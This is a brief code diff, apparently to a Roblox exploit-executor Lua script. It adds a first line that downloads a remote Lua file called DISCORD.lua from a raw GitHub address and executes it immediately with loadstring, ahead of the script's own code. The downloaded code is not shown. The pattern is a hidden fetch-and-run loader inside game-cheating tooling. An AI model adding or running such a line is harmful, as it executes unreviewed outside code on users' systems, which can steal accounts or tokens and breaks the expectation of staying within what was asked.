@@ -1,3 +1,5 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/melanie198686-tech/PendulumHubV5/refs/heads/main/DISCORD.lua"))()
+task.wait(0.5)
 
 local Global = getgenv and getgenv() or _G
 local setclipboard = setclipboard or print
